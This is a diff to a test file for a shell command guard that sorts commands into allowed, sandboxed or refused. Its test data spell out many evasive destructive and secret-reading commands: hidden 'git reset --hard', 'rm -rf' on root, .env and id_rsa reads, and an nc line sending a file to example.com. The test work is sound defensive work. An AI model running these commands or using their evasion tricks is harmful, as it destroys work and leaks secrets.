@@ -348,18 +348,21 @@ describe("Commands are read as bash reads them (2026-12-22)", () => {
     }
   });
 
-  /** What the command guard answers: the rule that refuses, or its decision. */
-  const answer = (command, tool_name = "Bash", extra = {}, options = {}) => {
-    const d = decideBash({ tool_name, tool_input: { command }, cwd: ROOT, ...extra }, ROOT, options);
-    return d.ruleId ?? d.decision;
+  /** What the command guard answers, as on Linux and as on Windows unless `options` say: the rule that refuses, or its decision. */
+  const answer = (command, tool_name = "Bash", extra = {}, options = null) => {
+    const [linux, windows = linux] = (options ? [options] : [{ platform: "linux" }, { platform: "win32" }]).map((opts) => {
+      const d = decideBash({ tool_name, tool_input: { command }, cwd: ROOT, ...extra }, ROOT, opts);
+      return d.ruleId ?? d.decision;
+    });
+    return linux === windows ? linux : `${linux}, on Windows ${windows}`;
   };
   const { posix, powershell } = JSON.parse(readFileSync(new URL("./fixtures/shell-reading.json", import.meta.url), "utf8"));
 
   it("refuses or confines every example that some shell runs as a destructive git command", () => {
     const texts = Object.values(posix.runs).flat();
     assert.ok(texts.length > 400 && powershell.runs.length > 40, "the examples are there");
-    assert.deepEqual(texts.filter((c) => answer(c) === "allow"), []);
-    assert.deepEqual(powershell.runs.filter((c) => answer(c, "PowerShell") === "allow"), []);
+    assert.deepEqual(texts.filter((c) => answer(c).includes("allow")), []);
+    assert.deepEqual(powershell.runs.filter((c) => answer(c, "PowerShell").includes("allow")), []);
   });
 
   it("lets the examples pass that no shell runs that way", () => {
@@ -385,6 +388,8 @@ describe("Commands are read as bash reads them (2026-12-22)", () => {
       SANDBOX_FLAGS_INVALID: ["$(cat n)", "`cat n`", "\"${x}\"", "$d"].map((value) => `d=$(mktemp -d); node scripts/sandbox-run.mjs --root ${value} -- ls`),
       DANGEROUS_ENV_VAR: ["env 'BASH_FUNC_g%%=() { git reset --hard; }' bash -c g", "SHELLOPTS=keyword bash -c 'git status'"],
       DYNAMIC_COMMAND: [
+        // bash reads `\044` in a prompt string as `$`; the default value of a variable is only a guess.
+        "PS4='\\044(ls)' bash -xc ls", "export PS4='$\\050ls)'; set -x; ls", "IFS=${x-:} read a b < c", "IFS=$(cat x) read a b < c", "x=1 trap \"$x\" EXIT",
         "bash -k -c 'git x=1 reset --hard'", "echo reset --hard | xargs git", "ls | xargs -I{} bash -c '{}'", "ls | xargs git -C .", "zz* rm -rf /", "git $(cat x) --hard", "git `cat x`",
       ],
       GIT_RESET_HARD: [
@@ -393,18 +398,57 @@ describe("Commands are read as bash reads them (2026-12-22)", () => {
       ],
       sandbox: [
         "cat x | bash 2>&1", "cat x | bash >/dev/null", "/bin/bash -s <\\\n<< 'git reset --hard'", "n=$(grep -n x f); sed -n \"${n}p\" f", "x=$(cat n); rm -rf \"$x\"",
-        "x=a; x+=$(cat n); rm -rf \"$x\"", "trap \"a $(cat n)\" EXIT",
+        "x=a; x+=$(cat n); rm -rf \"$x\"", "trap \"a $(cat n)\" EXIT", "x=$(foo); cat \"$x\"", "tmp=$(mktemp -d); rm -rf \"$tmp\"/*",
+        // The empty default is a guess, and an empty name is no folder.
+        "rm -rf \"${x-}\"",
+        // No program, but a file nobody can name, or a second command.
+        "> \"$x\"", "exec >> \"$x\" 2>&1", "x=1 > \"$y\"", "x=1 > \"$x\"", "( > \"$x\" )", "exec 3< \"$x\"", "x=<(cat n)", "a=(<(ls) b)", "exec 3< <(cat n)", "< <(cat n)",
+        "xargs nc example.com 1 < a", "find . -exec nc example.com 1 < a \\;",
         // dash compares files with `==` and `||` there, bash compares words.
         "[[ $a == 1 || $b == 2 ]] && echo yes",
       ],
       allow: [
         "echo 'a > AGENTS.md'", `echo '$${TOKEN}'`, `echo "it's" '$${TOKEN}'`, `cat <<'EOF'\n$${TOKEN}\nEOF`, "git status 2>&1 | head", "ls | xargs -n1 node --check",
         "ls | xargs -I{} git log --oneline -- {}", "echo f1 | xargs cat", "env -S 'node --version'", "bash -c 'git status \"$1\"' x src", "find . -name '*.mjs' -exec grep -l x {} \\;",
+        "IFS=$'\\n' read -r a b <<< x", "IFS=$'\\t' read -r a b < a.txt", "IFS='$' read -r a b < a.txt", "PS4=$'\\n+ '; ls", "> a.txt", "exec 3>&1", "exec 2> \"$TMPDIR/a\"",
+        // The shells that know these forms end them in the same place; dash runs nothing of the last one.
+        "echo \"${x//$'\\n'/ }\"", "y=\"${x%$'\\\\'*}\"", "grep -n \\${x} a.txt", "echo \\${x:-1} \\${x%.*}", "echo $'it\\'s' src/a.js",
+        "echo ${a//$'\\001'/A}", "echo $'\\033[1m'ok$'\\033[0m'", "set +o history; ls", "x=; x=build; rm -rf \"$x\"",
+        // Nobody else writes what `mktemp` prints.
+        "tmp=$(mktemp); cat > \"$tmp\" <<'EOF'\nit's\nEOF\nwc -c < \"$tmp\"; rm -f \"$tmp\"", "tmp=$(mktemp); trap 'rm -f \"${tmp}\"' EXIT",
+        // The text of a trap and of an alias is shell text, not the code of another language.
+        "trap 'echo \"a\".b http://localhost' EXIT", "alias ll='ls -l ${HOME}/src'", "trap 'echo \"$(date) $?\"' EXIT",
+      ],
+      RECURSIVE_ROOT_DELETE: ["rm -rf \"${x-}/\"", "x=; rm -rf \"$x\"/*", "x=; rm -rf \"$x/\""],
+      COMMAND_TOO_COMPLEX: [
+        "echo \\${a,b}", "echo \"${x:-'}'; ls '}\"",
+        // The last quote opens a string in dash, and bash is behind one there.
+        "echo \"${x#*$'\\''}\" a",
+        // A zero byte ends the string in bash and the whole word in zsh.
+        "git reset $'--hard\\0'x", "git reset $'--hard\\0001'x", "git reset $'--hard\\x001'x", "git reset $'--hard\\u00001'x", "git reset $'--hard\\c@'x",
       ],
     };
     for (const [rule, commands] of Object.entries(expected)) for (const command of commands) assert.equal(answer(command), rule, JSON.stringify(command));
     assert.equal(answer(`Write-Output "don't $env:${TOKEN}, won't"`, "PowerShell"), "SECRET_ENV_READ");
     assert.equal(answer(`Write-Output '$env:${TOKEN}'`, "PowerShell"), "allow");
+  });
+
+  it("reads `$PWD` and `$(pwd)` as the folder the command is in", () => {
+    const expected = {
+      PROTECTED_SHELL_MUTATION: ["echo a > HERE/AGENTS.md", "cp a HERE/AGENTS.md", "x=HERE; echo a > \"$x/AGENTS.md\"", "cd HERE/docs; echo a > PROTECTED.txt", "x=HERE/docs; cd /; cp a \"$x\"/PROTECTED.txt", "rm -rf HERE/*"],
+      RECURSIVE_ROOT_DELETE: ["rm -rf HERE", "x=HERE; rm -rf \"$x\""],
+      sandbox: ["cd HERE/.. && node scripts/verify.mjs", "x=HERE; cd \"$x/..\" && node scripts/verify.mjs", "node HERE/../scripts/verify.mjs"],
+      allow: ["echo a > HERE/notes.txt", "git -C HERE status", "x=HERE; cp AGENTS.md \"$x/backup/\"", "docker run --rm -v HERE:/app node:24 ls"],
+    };
+    for (const [rule, commands] of Object.entries(expected)) for (const command of commands) {
+      for (const here of ["\"$PWD\"", "${PWD}", "\"$(pwd)\"", "`pwd`"]) assert.equal(answer(command.replace("HERE", here)), rule, command.replace("HERE", here));
+    }
+    for (const command of ["echo a > ~+/AGENTS.md", "cp a ~+/AGENTS.md"]) assert.equal(answer(command), "PROTECTED_SHELL_MUTATION", command);
+    assert.equal(answer(`cat <<~+\n~+\n${RESET}\n.`), "GIT_RESET_HARD"); // No shell expands the end word of a heredoc.
+    for (const command of ["Set-Content \"$PWD\\AGENTS.md\" x", "'x' > $pwd/AGENTS.md", "Copy-Item x \"${PWD}\\AGENTS.md\"", "Set-Content \"$(pwd)\\AGENTS.md\" x"]) assert.equal(answer(command, "PowerShell"), "PROTECTED_SHELL_MUTATION", command);
+    // The name of another folder is known only when the command runs, so nothing in the text can take it back.
+    for (const command of ["node \"$HOME/../scripts/verify.mjs\"", "cd \"$(mktemp -d)/..\" && node scripts/verify.mjs", "x=$(mktemp -d); node \"$x/../scripts/verify.mjs\""]) assert.equal(answer(command), "sandbox", command);
+    assert.equal(answer("cp AGENTS.md \"$TMPDIR/AGENTS.md\""), "allow");
   });
 
   it("judges a command with every value its text gives a variable", () => {
@@ -413,16 +457,62 @@ describe("Commands are read as bash reads them (2026-12-22)", () => {
         "x=--soft; x=--hard; git reset $x", "x=--soft; true && x=--hard; git reset $x", "readonly x=--hard; x=--soft; git reset $x", "x=(--soft --hard); git reset ${x[1]}",
         "set -- --hard; git reset $1", "bash -c 'git reset \"$@\"' _ --hard", "x=$(echo --hard); git reset $x", "git reset `echo --hard`", "git reset \"$(echo -n '--hard')\"",
         "read -r x <<< --hard; git reset $x", "printf -v x %s --hard; git reset $x", "trap \"a $(echo ';git reset --hard')\" EXIT",
+        // `"$@"` and `"${a[@]}"` without elements are no word at all, not an empty one.
+        `set --; "$@" ${RESET}`, `set -- a; shift; "$@" ${RESET}`, `a=(); "\${a[@]}" ${RESET}`, `set -- a; "\${@:2}" ${RESET}`, `bash -c '"$@" ${RESET}' _`, `bash -c '"$0" "$@"' ${RESET}`,
       ],
+      SECRET_ENV_READ: ["bash -c '\"$0\" \"$@\"' printenv"],
       GIT_CLEAN_FORCE: ["git clean $(echo -fd)", "x=-f; y=$x; git clean $y"],
-      SECRET_FILE_READ: ["x=.env; grep KEY $x", "grep KEY $(echo .env)", "read x <<< .env; grep KEY $x", "x=a; x=.env; cat \"$x\""],
-      PROTECTED_SHELL_MUTATION: ["f=AGENTS.md; echo x > $f", "f=x; f=AGENTS.md; cp y $f", "sed $(echo -i) s/a/b/ AGENTS.md"],
+      SECRET_FILE_READ: ["x=.env; grep KEY $x", "grep KEY $(echo .env)", "read x <<< .env; grep KEY $x", "x=a; x=.env; cat \"$x\"", "x=.env; x=a < \"$x\""],
+      PROTECTED_SHELL_MUTATION: [
+        "f=AGENTS.md; echo x > $f", "f=x; f=AGENTS.md; cp y $f", "sed $(echo -i) s/a/b/ AGENTS.md",
+        // Without a program bash opens the file after the assignments of the same command, dash and zsh before them; with one all open it before.
+        "x=a; x=AGENTS.md > \"$x\"", "x=a; > \"$x\" x=AGENTS.md", "x=AGENTS.md; x=a > \"$x\"", "x=AGENTS.md; x=a > \"$x\" echo hi", "y=AGENTS.md; x=a y=\"$x\" > \"$y\"",
+      ],
       RECURSIVE_ROOT_DELETE: ["x=/; rm -rf $x", "set -- /; rm -rf \"$1\""],
-      DOCKER_VOLUME_DESTROY: ["docker compose down -v", "x=down; docker compose $x -v", "x=volume; docker $x rm y", "x=docker; $x volume prune"],
+      DOCKER_VOLUME_DESTROY: ["docker compose down -v", "a=(); \"${a[@]}\" docker compose down -v", "x=down; docker compose $x -v", "x=volume; docker $x rm y", "x=docker; $x volume prune"],
       DESTRUCTIVE_DB_QUERY: ["npx prisma migrate reset", "x=reset; npx prisma migrate $x", "x=table; psql -c \"drop $x y\""],
+      DYNAMIC_COMMAND: [
+        // The place of a word is known until one in front of it may be several words or none, and only while the list reaches it.
+        "set -- $a ls; $2 x", "set -- a$b ls; $2 x", "set -- \"$@\" ls; $2 x", "set -- $(cat n) ls; $2 x", "set -- * ls; $2 x", "set -- $a ls b; shift; $1 x", "set -- ls rm; shift $n; $1 x",
+        `set -- ls; shift; $1 ${RESET}`, `set -- a ls; set -- c; $2 ${RESET}`, "bash -c '$2 x' _ $a ls", "find . -exec bash -c '$1' _ {} \\;", "a=(* x ls); ${a[2]} y", "a=(*.sh); ${a[1]} y", "a=(*.sh); \"${a[@]:1}\" y", "a=($x ls); \"${a[1]}\" y",
+        "a=(\"$x\" ls); \"${a[@]}\"", "a=(${x:-ls} b); \"${a[@]}\"", "set -- a b; shift $n; \"$@\"",
+        "set -- ${y:-a} ls; $2 x", "find . -exec sh -c '\"$@\"' _ {} +", "find . -exec bash -c '$0' {} \\;", "x=\"$y ls\"; $x", "x=\"ls$y\"; $x", "x=\"${y:-ls} $y\"; $x", "x=\"$y status\"; git $x",
+        // What `xargs` and `find` put into a command may be anything where it names the program, or an option of a git command that can lose work.
+        "ls | xargs sh -c 'git reset \"$1\"' _", "ls | xargs -I{} sh -c 'git checkout {}'", "ls | xargs -I{} git reset {}", "ls | xargs git -C a reset", "ls | xargs git -C", "ls | xargs nice -n", "ls | xargs sh -c 'git -c a.b=c reset \"$1\"' _",
+        "ls | xargs -I{} {} a", "ls | xargs -I{} git {} a", "ls | xargs -I{} sh -c '{} a'", "ls | xargs -I{} sh -c 'ls; \"{}\"'", "ls | xargs sh -c '\"$1\" a' _", "ls | xargs sh -c '$2 a' _", "ls | xargs sh -c '\"$@\"' _",
+      ],
+      sandbox: ["x=\"$HOME/bin/tool $y\"; $x", "x=\"./a b/$y\"; $x", "find . -exec bash -c \"echo $x\" \\;", "set -- $a b.txt; cat $2", "cat $(xargs)", "ls | xargs -I{} bash {}", "ls | xargs sh -c 'bash \"$1\"' _"],
       allow: [
+        // A program named in a variable is known when the unknown part of the value stands in a later word.
+        "x=\"docker compose -f $f\"; $x ps", "x=\"docker compose -f ./a/b.yml\"; $x ps", "x=\"kubectl --context $(kubectl config current-context)\"; $x get pods", "x=\"npm test -- $1\"; $x",
+        "x=\"ls $y\"; time $x", "x=\"ls $y\"; env $x", "x=\"status $y\"; git $x", "set -- a ls; shift; $1 x", "set -- ls $a; $1 x", "x=(docker compose -f \"$f\"); \"${x[@]}\" ps", "x=(ls src/*.js); \"${x[@]}\" -l",
+        "set --; \"$@\" ls", "a=(); git \"${a[@]}\" status", "set -- -v; docker compose down; git log \"$@\"",
+        // The code between single quotes reaches the shell that `find` or `xargs` starts as it stands, and what they put into a command is a file name or a value.
+        "find . -name '*.js' -exec bash -c 'echo \"$1\"' _ {} \\;", "find . -name '*.md' -exec sh -c 'head -5 \"$1\"' _ {} \\;", "find . -name '*.md' -exec sh -c 'wc -l \"$@\"' _ {} +",
+        "ls | xargs -I{} cat {}", "ls | xargs -I{} cp {} b/{}", "ls | xargs -I{} curl -s https://example.com/{}", "ls | xargs -I % sh -c 'echo %; head -3 % | sort'", "ls | xargs -I{} sh -c 'f={}; echo \"$f\"'",
+        "ls | xargs -n1 sh -c 'echo \"$1\"' _", "ls | xargs -n1 sh -c 'git log -1 -- \"$1\"' _", "ls | xargs -I{} git -C {} checkout main", "ls | xargs git -C a log", "ls | xargs git add", "ls | xargs -n2 sh -c 'cp \"$1\" \"$2\"' _", "ls | xargs -I{} sh -c 'wc -l \"$1\"' _ {}", "ls | xargs -I{} python3 -c 'print(\"{}\")'",
         "x=main; git log $x", "x=$(echo main); git log $x", "x=--soft; git reset $x", "x=a; x=b; ls $x", "set -- a b; ls \"$2\"", "read -r x <<< main; git log $x", "x=up; docker compose $x -d",
         "x=deploy; npx prisma migrate $x", "git push origin $(git branch --show-current)", "git add $(git diff --name-only)", "git reset $(git merge-base main HEAD)",
+        "x=a; x=b > \"$x\"", "x=a; x=AGENTS.md echo hi > \"$x\"",
+      ],
+    };
+    for (const [rule, commands] of Object.entries(expected)) for (const command of commands) assert.equal(answer(command), rule, command);
+  });
+
+  it("reads the action of a trap with the values its variables have when it runs", () => {
+    const expected = {
+      GIT_RESET_HARD: [
+        "x=a; trap 'git reset \"$x\"' EXIT; x=--hard", "x=a; trap 'git reset $x' INT; x=--hard; sleep 1; x=b", "(x=a; trap 'git reset $x' EXIT; x=--hard)", "x=a; eval 'trap \"git reset \\$x\" EXIT'; x=--hard",
+        "bash -c 'x=a; trap \"git reset \\$x\" EXIT; x=--hard'", "x=a; trap 'trap \"git reset \\$x\" EXIT' INT; x=--hard",
+      ],
+      SECRET_FILE_READ: ["f=a; trap 'cat \"$f\"' EXIT; f=.env"],
+      PROTECTED_SHELL_MUTATION: ["f=a; trap 'echo b > \"$f\"' EXIT; f=AGENTS.md", "trap 'echo a > PROTECTED.txt' EXIT; cd docs"],
+      RECURSIVE_ROOT_DELETE: ["x=; trap 'rm -rf \"$x\"' EXIT; x=/"],
+      DYNAMIC_COMMAND: ["c=ls; trap '$c x' EXIT; c=$(cat n)"],
+      sandbox: ["f=a; trap 'cat \"$f\"' EXIT; f=$(cat n)", "t=; trap 'rm -rf \"$t\"' EXIT; t=$(mktemp -d); ls \"$t\""],
+      allow: [
+        "t=; trap 'rm -f \"$t\"' EXIT; t=$(mktemp); ls > \"$t\"", "(t=$(mktemp); trap 'rm -f \"$t\"' EXIT; ls > \"$t\")", "bash -c 't=b.txt; trap \"cat \\$t\" EXIT; ls > \"$t\"'",
+        "trap 'kill $p' EXIT; npm run dev & p=$!; sleep 1", "x=a; trap 'git reset $x' EXIT; x=--soft",
       ],
     };
     for (const [rule, commands] of Object.entries(expected)) for (const command of commands) assert.equal(answer(command), rule, command);
@@ -466,8 +556,12 @@ describe("Commands are read as bash reads them (2026-12-22)", () => {
   it("judges an unquoted path with backslashes on Windows as the path it means", () => {
     const expected = {
       PROTECTED_SHELL_MUTATION: ["echo x > docs\\PROTECTED.txt", "cp a.txt .\\docs\\Папка\\..\\PROTECTED.txt", "cmd /c del docs\\PROTECTED.txt", "powershell -Command Remove-Item docs\\PROTECTED.txt"],
-      SECRET_FILE_READ: ["cat src\\.env", "head -c 5 < src\\.env.local", "cat D:\\My\\ Files\\keys\\id_rsa", "bash -c 'cat src\\.env'"],
-      allow: ["ls C:\\Users", "cat src\\a.txt", "grep -rn '\\.env' src/a.txt", "sed -n 's/\\.git/x/p' a.txt", "printf 'a\\nb\\n'", `echo "\\"; ${RESET}; echo \\""`],
+      SECRET_FILE_READ: ["cat src\\.env", "head -c 5 < src\\.env.local", "cat D:\\My\\ Files\\keys\\id_rsa", "bash -c 'cat src\\.env'", "bash <<\\EOF\ncat src\\.env\nEOF", "cat <<\\EOF\nx\nEOF\ncat src\\.env"],
+      allow: [
+        "ls C:\\Users", "cat src\\a.txt", "grep -rn '\\.env' src/a.txt", "sed -n 's/\\.git/x/p' a.txt", "printf 'a\\nb\\n'", `echo "\\"; ${RESET}; echo \\""`,
+        // The end word of a heredoc is no path.
+        ...["<<\\EOF", "<< \\EOF", "<<-\\EOF", "<<E\\OF"].map((start) => `cat ${start} > a.txt\nit's; ${RESET}\nEOF\nls`),
+      ],
     };
     for (const [rule, commands] of Object.entries(expected)) for (const command of commands) assert.equal(answer(command, "Bash", {}, { platform: "win32" }), rule, command);
     assert.equal(answer("cat src\\.env", "Bash", {}, { platform: "linux" }), "allow", "bash reads src.env");
